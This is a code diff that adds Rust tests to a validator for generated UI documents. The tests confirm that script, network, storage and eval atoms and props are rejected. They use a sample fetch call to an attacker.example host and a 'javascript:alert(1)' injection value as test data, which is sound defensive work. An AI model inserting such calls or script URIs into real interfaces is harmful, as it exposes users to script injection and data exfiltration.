@@ -383,4 +383,46 @@ mod tests {
         assert!(decode(&format!("[2,1,{root},0]")).is_err());
         assert!(decode("[2,1]").is_err());
     }
+
+    fn envelope(root: Value) -> Value {
+        json!({ "kit_version": LENS_ATOM_KIT_VERSION, "apps_contract_version": LENS_APPS_CONTRACT_VERSION, "root": root })
+    }
+
+    /// Old case `unsafe_raw_atom_variants_are_rejected` (crates/oneiron/src/lens/tests/genui_validation.rs).
+    #[test]
+    fn unsafe_raw_atom_variants_are_rejected() {
+        for kind in ["raw_script", "script", "network_request", "storage_read", "eval"] {
+            let attempted = envelope(json!({
+                "id": "root",
+                "fallbackText": "unsafe atom",
+                "atom": { "kind": kind, "props": { "code": "fetch('https://attacker.example')" } },
+            }));
+            assert!(serde_json::from_value::<GeneratedLens>(attempted).is_err(), "unsafe atom kind {kind} should be rejected");
+        }
+    }
+
+    /// Old case `raw_script_network_storage_eval_props_are_rejected`: a raw prop is refused at each of the
+    /// three levels of a `self.ui` button.
+    #[test]
+    fn raw_script_network_storage_eval_props_are_rejected() {
+        let button = || json!({ "id": "refresh", "label": "Refresh", "action": { "command": "refresh_lens" } });
+        let control = |props: Value| json!({ "control": "button", "props": props });
+        let root = |atom: Value| envelope(json!({ "id": "root", "fallbackText": "refresh", "atom": atom }));
+        assert!(serde_json::from_value::<GeneratedLens>(root(json!({ "kind": "self_ui", "props": control(button()) }))).is_ok());
+        for forbidden in ["on_click", "script", "src", "href", "fetch", "storage", "eval"] {
+            let mut props = button();
+            props[forbidden] = json!("javascript:alert(1)");
+            let mut wrapped = control(button());
+            wrapped[forbidden] = json!("javascript:alert(1)");
+            let mut atom = json!({ "kind": "self_ui", "props": control(button()) });
+            atom[forbidden] = json!("javascript:alert(1)");
+            for attempted in [
+                root(json!({ "kind": "self_ui", "props": control(props) })),
+                root(json!({ "kind": "self_ui", "props": wrapped })),
+                root(atom),
+            ] {
+                assert!(serde_json::from_value::<GeneratedLens>(attempted.clone()).is_err(), "{forbidden}: {attempted}");
+            }
+        }
+    }
 }
